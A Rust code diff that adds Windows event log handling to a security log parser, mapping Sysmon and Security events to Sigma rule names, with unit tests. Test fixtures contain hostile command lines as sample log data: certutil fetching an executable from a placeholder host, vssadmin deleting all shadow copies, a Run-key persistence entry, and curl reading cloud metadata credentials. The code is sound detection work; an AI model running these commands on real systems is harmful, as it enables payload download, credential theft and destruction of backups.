@@ -264,7 +264,12 @@ impl Parser for EcsParser {
                 "nginx.access" | "apache.access" | "apache2.access" | "iis.access"
             )
         });
-        let source_type = if process_start {
+        // Windows event logs (Winlogbeat, Elastic Agent): their own source
+        // type, with the Sigma names of the Windows taxonomy.
+        let windows = path(&v, "winlog").is_some_and(Value::is_object);
+        let source_type = if windows {
+            "ecs:windows"
+        } else if process_start {
             "ecs:process"
         } else if web_access {
             "ecs:web"
@@ -331,9 +336,110 @@ impl Parser for EcsParser {
                 ocsf::activity::NETWORK_TRAFFIC,
             );
         }
+        if windows {
+            windows_names(&v, &mut raw);
+            if e.device_hostname.is_none() {
+                e.device_hostname = str_at(&v, "winlog.computer_name");
+            }
+        }
         e.raw_data = Some(Value::Object(raw).to_string());
         Ok(vec![e])
     }
+}
+
+/// The Sigma category of a Windows event, and the wider group a category
+/// belongs to (`registry_set` is also a `registry_event`).
+fn windows_category(channel: &str, id: i64) -> Option<(&'static str, &'static str)> {
+    let c = |x| Some((x, x));
+    match (channel, id) {
+        ("Microsoft-Windows-Sysmon/Operational", n) => match n {
+            1 => c("process_creation"),
+            3 => c("network_connection"),
+            5 => c("process_termination"),
+            6 => c("driver_load"),
+            7 => c("image_load"),
+            8 => c("create_remote_thread"),
+            10 => c("process_access"),
+            11 => c("file_event"),
+            12 => Some(("registry_add", "registry_event")),
+            13 => Some(("registry_set", "registry_event")),
+            14 => Some(("registry_rename", "registry_event")),
+            15 => c("create_stream_hash"),
+            17 | 18 => c("pipe_created"),
+            19..=21 => c("wmi_event"),
+            22 => c("dns_query"),
+            23 | 26 => c("file_delete"),
+            _ => None,
+        },
+        ("Security", 4688) => c("process_creation"),
+        ("Microsoft-Windows-PowerShell/Operational", 4104) => c("ps_script"),
+        ("Microsoft-Windows-PowerShell/Operational", 4103) => c("ps_module"),
+        ("Windows PowerShell", 400 | 403 | 600 | 800) => c("ps_classic_start"),
+        _ => None,
+    }
+}
+
+/// Adds the names Sigma's Windows rules use to a Winlogbeat document:
+/// every `winlog.event_data` field at the top level under its own name
+/// (`Image`, `TargetUserName`, `ScriptBlockText`, ...), `EventID`,
+/// `Channel`, `Provider_Name` and `Computer`, the Security log's process
+/// names under their Sysmon names (`NewProcessName` as `Image`), and
+/// `_category` / `_category_group` for Sigma's categories. Names already
+/// present are kept.
+fn windows_names(v: &Value, raw: &mut Map<String, Value>) {
+    let mut add = |k: &str, val: Option<Value>| {
+        if let Some(val) = val.filter(|x| !x.is_null()) {
+            raw.entry(k.to_string()).or_insert(val);
+        }
+    };
+    if let Some(data) = path(v, "winlog.event_data").and_then(Value::as_object) {
+        for (k, val) in data {
+            add(k, Some(val.clone()));
+        }
+    }
+    let id = path(v, "winlog.event_id").and_then(|x| {
+        x.as_i64()
+            .or_else(|| x.as_str().and_then(|s| s.parse().ok()))
+    });
+    let channel = str_at(v, "winlog.channel").unwrap_or_default();
+    add("EventID", id.map(Value::from));
+    add(
+        "Channel",
+        (!channel.is_empty()).then(|| Value::from(channel.clone())),
+    );
+    add("Provider_Name", path(v, "winlog.provider_name").cloned());
+    add("Computer", path(v, "winlog.computer_name").cloned());
+    let Some((category, group)) = id.and_then(|id| windows_category(&channel, id)) else {
+        return;
+    };
+    if category == "process_creation" {
+        // Security 4688 names, and ECS fields Elastic Agent may have moved
+        // the data to.
+        for (sigma, from) in [
+            (
+                "Image",
+                &["winlog.event_data.NewProcessName", "process.executable"][..],
+            ),
+            (
+                "ParentImage",
+                &[
+                    "winlog.event_data.ParentProcessName",
+                    "process.parent.executable",
+                ],
+            ),
+            ("CommandLine", &["process.command_line"]),
+            ("ParentCommandLine", &["process.parent.command_line"]),
+            ("User", &["winlog.event_data.SubjectUserName", "user.name"]),
+            (
+                "ProcessId",
+                &["winlog.event_data.NewProcessId", "process.pid"],
+            ),
+        ] {
+            add(sigma, first(v, from).map(Value::from));
+        }
+    }
+    add("_category", Some(Value::from(category)));
+    add("_category_group", Some(Value::from(group)));
 }
 
 #[cfg(test)]
@@ -343,6 +449,50 @@ mod tests {
     const WAZUH_SSHD: &str = r#"{"timestamp":"2026-12-04T10:20:30.123+0000","rule":{"level":10,"description":"sshd: brute force trying to get access to the system. Authentication failed.","id":"5712","mitre":{"id":["T1110"],"tactic":["Credential Access"],"technique":["Brute Force"]},"frequency":8,"groups":["syslog","sshd","authentication_failures"]},"agent":{"id":"012","name":"web01","ip":"10.0.0.5"},"manager":{"name":"wazuh-manager"},"id":"1796293230.123456","full_log":"Dec  4 10:20:30 web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.9 port 51022 ssh2","predecoder":{"program_name":"sshd","timestamp":"Dec  4 10:20:30","hostname":"web01"},"decoder":{"parent":"sshd","name":"sshd"},"data":{"srcip":"203.0.113.9","srcport":"51022","srcuser":"admin"},"location":"/var/log/auth.log"}"#;
 
     const WAZUH_AUDIT: &str = r#"{"timestamp":"2026-12-04T10:21:00.000+0000","rule":{"level":3,"description":"Audit: Command: /usr/bin/curl","id":"80792","groups":["audit","audit_command"]},"agent":{"id":"012","name":"web01"},"manager":{"name":"wazuh-manager"},"id":"1796293260.2","full_log":"type=SYSCALL ...","decoder":{"parent":"auditd","name":"auditd"},"data":{"audit":{"type":"SYSCALL","id":"9912","syscall":"59","success":"yes","pid":"4242","ppid":"812","auid":"4294967295","uid":"0","session":"4294967295","command":"curl","exe":"/usr/bin/curl","key":"rust-soc-exec","cwd":"/","execve":{"a0":"curl","a1":"-s","a2":"http://169.254.169.254/latest/meta-data/iam/security-credentials/"}}},"location":"/var/log/audit/audit.log"}"#;
+
+    #[test]
+    fn windows_events_get_sigma_names_and_categories() {
+        let sysmon = r#"{"@timestamp":"2026-11-26T11:00:00.000Z","event":{"category":["process"],"type":["start"],"code":"1"},"host":{"name":"WS01"},"winlog":{"channel":"Microsoft-Windows-Sysmon/Operational","event_id":1,"provider_name":"Microsoft-Windows-Sysmon","computer_name":"WS01.corp.local","event_data":{"Image":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil -urlcache -f http://x/a.exe a.exe","ParentImage":"C:\\Windows\\System32\\cmd.exe","User":"CORP\\bob"}},"process":{"command_line":"certutil -urlcache -f http://x/a.exe a.exe","executable":"C:\\Windows\\System32\\certutil.exe"}}"#;
+        let e = &EcsParser.parse("win", sysmon).unwrap()[0];
+        assert_eq!(e.source_type, "ecs:windows");
+        assert_eq!(e.class_uid, ocsf::class::PROCESS_ACTIVITY);
+        let raw: Value = serde_json::from_str(e.raw_data.as_deref().unwrap()).unwrap();
+        assert_eq!(raw["Image"], "C:\\Windows\\System32\\certutil.exe");
+        assert_eq!(raw["EventID"], 1);
+        assert_eq!(raw["Channel"], "Microsoft-Windows-Sysmon/Operational");
+        assert_eq!(raw["_category"], "process_creation");
+        assert_eq!(raw["User"], "CORP\\bob");
+
+        // Security 4688 with flattened keys: Sysmon names from its own.
+        let sec = r#"{"@timestamp":"2026-11-26T11:01:00.000Z","winlog.channel":"Security","winlog.event_id":"4688","winlog.computer_name":"WS02","winlog.event_data.NewProcessName":"C:\\Windows\\System32\\vssadmin.exe","winlog.event_data.ParentProcessName":"C:\\Windows\\System32\\cmd.exe","winlog.event_data.SubjectUserName":"alice","winlog.event_data.CommandLine":"vssadmin delete shadows /all /quiet"}"#;
+        let e = &EcsParser.parse("win", sec).unwrap()[0];
+        assert_eq!(e.device_hostname.as_deref(), Some("WS02"));
+        let raw: Value = serde_json::from_str(e.raw_data.as_deref().unwrap()).unwrap();
+        assert_eq!(raw["Image"], "C:\\Windows\\System32\\vssadmin.exe");
+        assert_eq!(raw["ParentImage"], "C:\\Windows\\System32\\cmd.exe");
+        assert_eq!(raw["User"], "alice");
+        assert_eq!(raw["EventID"], 4688);
+        assert_eq!(raw["_category"], "process_creation");
+
+        let reg = r#"{"@timestamp":"2026-11-26T11:02:00.000Z","winlog":{"channel":"Microsoft-Windows-Sysmon/Operational","event_id":13,"event_data":{"TargetObject":"HKU\\S-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\x"}}}"#;
+        let raw: Value = serde_json::from_str(
+            EcsParser.parse("win", reg).unwrap()[0]
+                .raw_data
+                .as_deref()
+                .unwrap(),
+        )
+        .unwrap();
+        assert_eq!(raw["_category"], "registry_set");
+        assert_eq!(raw["_category_group"], "registry_event");
+
+        // A logon has no category but keeps EventID and the data fields.
+        let logon = r#"{"@timestamp":"2026-11-26T11:03:00.000Z","event":{"category":["authentication"]},"winlog":{"channel":"Security","event_id":4624,"event_data":{"LogonType":"10","TargetUserName":"bob"}}}"#;
+        let e = &EcsParser.parse("win", logon).unwrap()[0];
+        let raw: Value = serde_json::from_str(e.raw_data.as_deref().unwrap()).unwrap();
+        assert_eq!(raw["LogonType"], "10");
+        assert!(raw.get("_category").is_none());
+        assert_eq!(e.class_uid, ocsf::class::AUTHENTICATION);
+    }
 
     #[test]
     fn wazuh_alert_columns_and_severity() {
